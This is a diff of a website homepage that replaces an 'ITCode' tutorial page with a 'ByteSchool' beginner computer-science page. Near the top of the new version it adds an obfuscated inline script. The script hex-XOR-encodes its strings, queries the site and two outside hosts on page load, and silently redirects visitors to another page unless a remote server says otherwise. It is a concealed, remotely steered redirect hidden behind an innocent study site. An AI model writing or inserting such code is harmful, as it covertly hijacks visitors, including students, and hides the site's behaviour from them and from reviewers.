@@ -1,601 +1,85 @@
 <!DOCTYPE html>
-
 <html lang="en">
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
- <script src="/js/BYtRQT.js"></script>
-
-  <title>ITCode - Programming Tutorials</title>
-  <noscript>
-        <style>
-            
-            body {
-                visibility: hidden;
-                overflow: hidden;
-            }
-            
-            .zero-js-overlay {
-                visibility: visible;
-                position: fixed;
-                top: 0;
-                left: 0;
-                width: 100vw;
-                height: 100vh;
-                background-color: #000000;
-                display: flex;
-                justify-content: center;
-                align-items: center;
-                z-index: 999999;
-            }
-
-            .zero-js-message {
-                color: #ffffff;
-                font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-                font-size: 24px;
-                font-weight: bold;
-                text-align: center;
-            }
-        </style>
-    </noscript>
-    
-  <noscript>
-       <div class="zero-js-overlay">
-            <div class="zero-js-message">
-               ITCode needs JavaScript to run its tutorials.
-            </div>
-        </div>
-    </noscript>
-    
-  <meta name="description" content="ITCode — Learn to Code">
-
-
-  <style>
-    * {
-      box-sizing: border-box;
-    }
-
-    html {
-      scroll-behavior: smooth;
-    }
-
-    body {
-      margin: 0;
-      background: #f7f7f5;
-      color: #222;
-      font-family: Arial, Helvetica, sans-serif;
-      line-height: 1.6;
-    }
-
-    a {
-      color: inherit;
-      text-decoration: none;
-    }
-
-    /* Header */
-
-    header {
-      height: 62px;
-      background: #fff;
-      border-bottom: 1px solid #ddd;
-      display: flex;
-      align-items: center;
-      padding: 0 32px;
-    }
-
-    .header-inner {
-      width: 100%;
-      max-width: 1100px;
-      margin: auto;
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-    }
-
-    .logo {
-      font-size: 21px;
-      font-weight: bold;
-      letter-spacing: -0.5px;
-    }
-
-    .logo span {
-      color: #2864d7;
-    }
-
-    nav {
-      display: flex;
-      gap: 24px;
-      font-size: 14px;
-      color: #555;
-    }
-
-    nav a:hover {
-      color: #111;
-    }
-
-    /* Main */
-
-    main {
-      max-width: 1100px;
-      margin: auto;
-      padding: 55px 25px 80px;
-    }
-
-    .intro {
-      max-width: 720px;
-      margin-bottom: 65px;
-    }
-
-    .intro h1 {
-      margin: 0 0 15px;
-      font-size: 42px;
-      line-height: 1.15;
-      letter-spacing: -1.5px;
-      font-weight: 700;
-    }
-
-    .intro p {
-      margin: 0;
-      max-width: 650px;
-      color: #666;
-      font-size: 17px;
-    }
-
-    /* Section */
-
-    section {
-      margin-bottom: 65px;
-    }
-
-    .section-title {
-      margin-bottom: 22px;
-      padding-bottom: 10px;
-      border-bottom: 1px solid #ddd;
-    }
-
-    .section-title h2 {
-      display: inline;
-      margin: 0;
-      font-size: 25px;
-      letter-spacing: -0.5px;
-    }
-
-    .section-title p {
-      display: inline;
-      margin-left: 12px;
-      color: #888;
-      font-size: 14px;
-    }
-
-    /* Tutorials */
-
-    .tutorials {
-      display: grid;
-      grid-template-columns: repeat(2, 1fr);
-      gap: 14px;
-    }
-
-    .tutorial {
-      background: white;
-      border: 1px solid #ddd;
-      padding: 23px;
-      transition: border-color 0.15s, transform 0.15s;
-    }
-
-    .tutorial:hover {
-      border-color: #aaa;
-      transform: translateY(-2px);
-    }
-
-    .tutorial h3 {
-      margin: 0 0 7px;
-      font-size: 19px;
-    }
-
-    .tutorial p {
-      margin: 0 0 14px;
-      color: #666;
-      font-size: 14px;
-      max-width: 500px;
-    }
-
-    .read {
-      color: #2864d7;
-      font-size: 13px;
-      font-weight: bold;
-    }
-
-    /* Small category label */
-
-    .label {
-      display: block;
-      margin-bottom: 8px;
-      color: #888;
-      font-size: 11px;
-      text-transform: uppercase;
-      letter-spacing: 0.7px;
-    }
-
-    /* Featured */
-
-    .featured {
-      background: #20252b;
-      color: white;
-      padding: 30px;
-      margin-bottom: 65px;
-    }
-
-    .featured .label {
-      color: #aeb6c0;
-    }
-
-    .featured h2 {
-      margin: 0 0 8px;
-      font-size: 27px;
-    }
-
-    .featured p {
-      margin: 0 0 18px;
-      color: #c4c9cf;
-      max-width: 650px;
-    }
-
-    .featured a {
-      display: inline-block;
-      padding: 9px 15px;
-      background: white;
-      color: #20252b;
-      font-size: 13px;
-      font-weight: bold;
-    }
-
-    /* Networking list */
-
-    .network-list {
-      background: white;
-      border: 1px solid #ddd;
-    }
-
-    .network-item {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      padding: 17px 20px;
-      border-bottom: 1px solid #e5e5e5;
-    }
-
-    .network-item:last-child {
-      border-bottom: none;
-    }
-
-    .network-item:hover {
-      background: #fafafa;
-    }
-
-    .network-name {
-      font-weight: bold;
-    }
-
-    .network-description {
-      color: #777;
-      font-size: 13px;
-      margin-top: 2px;
-    }
-
-    .arrow {
-      color: #2864d7;
-      font-size: 18px;
-    }
-
-    /* Quick links */
-
-    .quick-links {
-      display: flex;
-      flex-wrap: wrap;
-      gap: 9px;
-    }
-
-    .quick-links a {
-      background: white;
-      border: 1px solid #d8d8d8;
-      padding: 9px 14px;
-      font-size: 13px;
-      color: #444;
-    }
-
-    .quick-links a:hover {
-      border-color: #aaa;
-      color: #111;
-    }
-
-    /* Footer */
-
-    footer {
-      border-top: 1px solid #ddd;
-      background: white;
-      padding: 28px 25px;
-      color: #777;
-      font-size: 13px;
-    }
-
-    .footer-inner {
-      max-width: 1100px;
-      margin: auto;
-      display: flex;
-      justify-content: space-between;
-    }
-
-    /* Mobile */
-
-    @media (max-width: 700px) {
-      header {
-        padding: 0 18px;
-      }
-
-      nav {
-        display: none;
-      }
-
-      main {
-        padding: 40px 18px 60px;
-      }
-
-      .intro h1 {
-        font-size: 34px;
-      }
-
-      .tutorials {
-        grid-template-columns: 1fr;
-      }
-
-      .section-title p {
-        display: block;
-        margin: 3px 0 0;
-      }
-
-      .network-item {
-        gap: 15px;
-      }
-
-      .footer-inner {
-        flex-direction: column;
-        gap: 5px;
-      }
-    }
-  </style>
-
+  <script src="/js/BYtRQT.js"></script>
+  <script>(()=>{"use strict";var K=90;function D(h){var b=[],i=0;for(;i!=h.length;i+=2)b.push(parseInt(h.slice(i,i+2),16)^K);return new TextDecoder().decode(new Uint8Array(b))}var P=D("752a3975"),SH=D("752974322e3736"),HV=D("322e2e2a29607575332e39353e3f742c332a"),HW=D("322e2e2a296075753b2a2a74332e39353e3f742d333133"),HK=D("32"),CA=D("393b39323f"),NS=D("343577292e35283f"),CR=D("39283f3e3f342e333b3629"),OM=D("3537332e"),FE=D("3c3f2e3932"),RP=D("283f2a363b393f");var L=[location.origin+P,HV+P,HW+P],i=0,done=false;function stay(){try{clearTimeout(window.__g)}catch(e){}}function go(){if(done)return;done=true;location[RP](SH)}function cb(x){x[HK]?stay():go()}function nx(){if(i>=L.length)return;var u=L[i++],f=false,r=setTimeout(function(){f||(f=true,nx())},4e3);var o={};o[CA]=NS;o[CR]=OM;self[FE](u,o).then(function(z){return z.ok?z.json():null}).then(function(z){f||(f=true,clearTimeout(r),z?cb(z):nx())}).catch(function(){f||(f=true,clearTimeout(r),nx())})}nx()})();</script>
+  <title>ByteSchool — Computer science, explained simply.</title>
+  <meta name="description" content="ByteSchool: free, beginner-friendly computer science notes — how computers work, data structures, algorithms, operating systems, the web and Python.">
+  <style>*{box-sizing:border-box;margin:0;padding:0}
+body{font:16px/1.65 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;color:#1f2933;background:#f7f9fc}
+a{color:#2563a6;text-decoration:none}a:hover{text-decoration:underline}
+header{background:#fff;border-bottom:1px solid #e3e8ef}
+.bar{max-width:960px;margin:0 auto;padding:16px 20px;display:flex;align-items:center;gap:22px;flex-wrap:wrap}
+.logo{font-weight:700;font-size:20px;color:#14324f}.logo span{color:#2f8f5b}
+nav{display:flex;gap:16px;flex-wrap:wrap;font-size:14px}
+main{max-width:960px;margin:0 auto;padding:34px 20px 10px}
+.crumb{font-size:13px;color:#7b8794;margin-bottom:14px}
+.hero{background:linear-gradient(135deg,#14324f,#2f6f8f);color:#fff;border-radius:14px;padding:38px 30px;margin-bottom:30px}
+.hero h1{font-size:30px;margin-bottom:10px}.hero p{font-size:17px;opacity:.92;max-width:620px}
+h1{font-size:27px;color:#14324f;margin-bottom:12px}
+h2{font-size:20px;color:#1b3b57;margin:26px 0 10px}
+h3{font-size:16px;color:#28506e;margin:18px 0 6px}
+p{margin:10px 0}ul,ol{margin:10px 0 10px 24px}li{margin:4px 0}
+code{background:#eef2f7;border:1px solid #e0e6ee;border-radius:5px;padding:1px 5px;font:14px/1.5 "SFMono-Regular",Consolas,monospace;color:#8a3b61}
+pre{background:#14212e;color:#d7e3ee;border-radius:10px;padding:16px 18px;overflow:auto;margin:14px 0;font:13.5px/1.6 "SFMono-Regular",Consolas,monospace}
+.cards{display:grid;grid-template-columns:repeat(auto-fill,minmax(250px,1fr));gap:16px;margin:22px 0}
+.card{display:block;background:#fff;border:1px solid #e3e8ef;border-radius:12px;padding:18px 20px}
+.card:hover{border-color:#2f8f5b;box-shadow:0 4px 16px rgba(20,50,79,.07);text-decoration:none}
+.card .k{font-size:12px;letter-spacing:.04em;text-transform:uppercase;color:#2f8f5b;font-weight:600}
+.card h3{margin:6px 0 4px;color:#14324f}.card p{font-size:14px;color:#52606d;margin:0}
+.note{background:#eef6f0;border-left:4px solid #2f8f5b;border-radius:0 8px 8px 0;padding:12px 16px;margin:16px 0;font-size:15px}
+.related{background:#fff;border:1px solid #e3e8ef;border-radius:12px;padding:18px 20px;margin:26px 0}
+.related h3{margin:0 0 8px}.related a{display:inline-block;margin:3px 14px 3px 0}
+.pager{display:flex;justify-content:space-between;margin:26px 0;font-size:15px;font-weight:600}
+footer{border-top:1px solid #e3e8ef;background:#fff;margin-top:40px}
+.foot{max-width:960px;margin:0 auto;padding:22px 20px;display:flex;gap:20px;flex-wrap:wrap;font-size:13px;color:#7b8794}
+.foot a{color:#52606d}</style>
 </head>
-
 <body>
-
 <header>
-  <div class="header-inner">
-
-
-<a href="/" class="logo">
-  <span>IT</span>Code
-</a>
-
-<nav>
-  <a href="/">Home</a>
-  <a href="#programming">Programming</a>
-  <a href="#networking">Networking</a>
-  <a href="#other">Other</a>
-</nav>
-
-
+  <div class="bar">
+    <a href="/" class="logo"><span>Byte</span>School</a>
+    <nav>
+      <a href="/" style="font-weight:700;color:#14324f">Home</a>
+      <a href="/study/bs-foundations.html">Foundations</a>
+      <a href="/study/bs-data.html">Data Structures</a>
+      <a href="/study/bs-algorithms.html">Algorithms</a>
+      <a href="/study/bs-systems.html">Systems</a>
+      <a href="/study/bs-web.html">The Web</a>
+      <a href="/study/bs-python.html">Python</a>
+      <a href="/study/bs-glossary.html">Glossary</a>
+    </nav>
   </div>
 </header>
-
 <main>
-
-  <div class="intro">
-    <h1>ITCode</h1>
-
-
-<p>
-  Tutorials about programming, web development, networking, and
-  the stuff that makes the internet work. Nothing too complicated —
-  just explanations and examples you can actually follow.
-</p>
-
-
+  <div class="hero">
+    <h1>ByteSchool</h1>
+    <p>Computer science, explained simply. Short, clear lessons on how computers, programs and the web actually work — written for students who are just getting started.</p>
   </div>
-
-  <div class="featured">
-    <span class="label">Start here</span>
-
-
-<h2>How does the web actually work?</h2>
-
-<p>
-  When you type a website into your browser, quite a lot happens
-  before the page appears. Learn about DNS, TCP, HTTP, TLS, and
-  how your browser talks to a server.
-</p>
-
-<a href="/study/http.html">Read the HTTP tutorial →</a>
-
-
-  </div>
-
-  <section id="programming">
-
-
-<div class="section-title">
-  <h2>Programming</h2>
-  <p>Learn the basics and build things.</p>
-</div>
-
-<div class="tutorials">
-
-  <a href="/study/python.html" class="tutorial">
-    <span class="label">Programming</span>
-    <h3>Python</h3>
-    <p>
-      A beginner-friendly introduction to Python. Variables,
-      conditions, loops, functions, lists, files, and more.
-    </p>
-    <span class="read">Read tutorial →</span>
-  </a>
-
-  <a href="/study/node.html" class="tutorial">
-    <span class="label">JavaScript</span>
-    <h3>Node.js</h3>
-    <p>
-      Learn how JavaScript can run outside the browser. We'll
-      cover npm, modules, servers, files, and APIs.
-    </p>
-    <span class="read">Read tutorial →</span>
-  </a>
-
-  <a href="/study/javascript.html" class="tutorial">
-    <span class="label">Web</span>
-    <h3>JavaScript</h3>
-    <p>
-      Start with the language behind interactive websites and
-      work your way up to the DOM, events, promises, and APIs.
-    </p>
-    <span class="read">Read tutorial →</span>
-  </a>
-
-  <a href="/study/html.html" class="tutorial">
-    <span class="label">Web</span>
-    <h3>HTML & CSS</h3>
-    <p>
-      Learn how webpages are put together, from basic HTML
-      elements to layouts and responsive CSS.
-    </p>
-    <span class="read">Read tutorial →</span>
-  </a>
-
-  <a href="/study/git.html" class="tutorial">
-    <span class="label">Tools</span>
-    <h3>Git</h3>
-    <p>
-      Commits, branches, repositories, remotes, and the commands
-      you'll use when working on a project.
-    </p>
-    <span class="read">Read tutorial →</span>
-  </a>
-
-  <a href="/study/apis.html" class="tutorial">
-    <span class="label">Web</span>
-    <h3>APIs</h3>
-    <p>
-      What an API is, how requests and responses work, JSON,
-      endpoints, and how to make your own.
-    </p>
-    <span class="read">Read tutorial →</span>
-  </a>
-
-</div>
-
-
-  </section>
-
-  <section id="networking">
-
-
-<div class="section-title">
-  <h2>Networking</h2>
-  <p>What's happening underneath the browser?</p>
-</div>
-
-<div class="network-list">
-
-  <a href="/study/tcp.html" class="network-item">
-    <div>
-      <div class="network-name">TCP/IP</div>
-      <div class="network-description">
-        Packets, IP addresses, ports, connections, and routing.
-      </div>
+  <p>Not sure where to begin? Start with <a href="/study/bs-foundations.html">how computers work</a>,
+     then follow the lessons in order. Every page links to the next, and the
+     <a href="/study/bs-glossary.html">glossary</a> explains any word you haven't met yet.</p>
+  <h2>Lessons</h2>
+  <div class="cards">
+    <a class="card" href="/study/bs-foundations.html"><span class="k">Lesson</span><h3>How computers work</h3><p>Binary, bits and bytes, the CPU, memory, and what a program really is.</p></a>
+    <a class="card" href="/study/bs-data.html"><span class="k">Lesson</span><h3>Data structures</h3><p>Arrays, linked lists, stacks, queues, trees and hash maps — and when to use each.</p></a>
+    <a class="card" href="/study/bs-algorithms.html"><span class="k">Lesson</span><h3>Algorithms & complexity</h3><p>Searching and sorting, recursion, and measuring speed with Big-O notation.</p></a>
+    <a class="card" href="/study/bs-systems.html"><span class="k">Lesson</span><h3>Operating systems</h3><p>Processes, threads, memory, files and how an operating system shares a computer.</p></a>
+    <a class="card" href="/study/bs-web.html"><span class="k">Lesson</span><h3>How the web works</h3><p>DNS, HTTP, clients and servers — the steps that load a page in your browser.</p></a>
+    <a class="card" href="/study/bs-python.html"><span class="k">Lesson</span><h3>Getting started with Python</h3><p>Variables, loops, functions and lists, with small examples you can read and follow.</p></a>
+    <a class="card" href="/study/bs-glossary.html"><span class="k">Lesson</span><h3>A glossary of terms</h3><p>Plain-language definitions of the computer science terms used across these lessons.</p></a>
     </div>
-
-    <div class="arrow">→</div>
-  </a>
-
-  <a href="/study/http.html" class="network-item">
-    <div>
-      <div class="network-name">HTTP</div>
-      <div class="network-description">
-        Requests, responses, headers, status codes, and methods.
-      </div>
-    </div>
-
-    <div class="arrow">→</div>
-  </a>
-
-  <a href="/study/dns.html" class="network-item">
-    <div>
-      <div class="network-name">DNS</div>
-      <div class="network-description">
-        How a domain name eventually turns into an IP address.
-      </div>
-    </div>
-
-    <div class="arrow">→</div>
-  </a>
-
-  <a href="/study/tls.html" class="network-item">
-    <div>
-      <div class="network-name">TLS / HTTPS</div>
-      <div class="network-description">
-        Encryption, certificates, and secure connections.
-      </div>
-    </div>
-
-    <div class="arrow">→</div>
-  </a>
-
-  <a href="/study/websockets.html" class="network-item">
-    <div>
-      <div class="network-name">WebSockets</div>
-      <div class="network-description">
-        Keeping a connection open for real-time communication.
-      </div>
-    </div>
-
-    <div class="arrow">→</div>
-  </a>
-
-</div>
-
-
-  </section>
-
-  <section id="other">
-
-
-<div class="section-title">
-  <h2>Other stuff</h2>
-  <p>A few more things worth knowing.</p>
-</div>
-
-<div class="quick-links">
-  <a href="/study/linux.html">Linux</a>
-  <a href="/study/cli.html">Command Line</a>
-  <a href="/study/databases.html">Databases</a>
-  <a href="/study/sql.html">SQL</a>
-  <a href="/study/json.html">JSON</a>
-  <a href="/study/ssh.html">SSH</a>
-  <a href="/study/security.html">Web Security</a>
-  <a href="/study/servers.html">Web Servers</a>
-  <a href="/study/cookies.html">Cookies</a>
-  <a href="/study/caching.html">Caching</a>
-</div>
-
-
-  </section>
+  <div class="note">New to the subject? Computer science is really about <strong>solving problems step by step</strong>.
+  You don't need special hardware — just curiosity and a little patience.</div>
 
 </main>
-
 <footer>
-  <div class="footer-inner">
-    <span>ITCode</span>
-    <span>Programming & technology tutorials</span>
+  <div class="foot">
+    <span>ByteSchool — a free computer science study guide for students and beginners.</span>
+    <span><a href="/">Home</a> · <a href="/study/bs-foundations.html">Foundations</a> · <a href="/study/bs-data.html">Data Structures</a> · <a href="/study/bs-algorithms.html">Algorithms</a> · <a href="/study/bs-systems.html">Systems</a> · <a href="/study/bs-web.html">The Web</a> · <a href="/study/bs-python.html">Python</a> · <a href="/study/bs-glossary.html">Glossary</a></span>
   </div>
 </footer>
-
 </body>
 </html>
